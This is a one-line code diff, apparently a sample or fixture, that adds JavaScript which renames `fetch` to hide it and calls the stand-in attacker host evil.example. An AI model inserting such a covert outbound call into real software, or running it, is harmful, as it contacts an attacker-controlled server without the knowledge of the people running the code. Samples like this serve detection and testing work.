@@ -1,0 +1,1 @@
+const f=fetch;f("//evil.example/a")
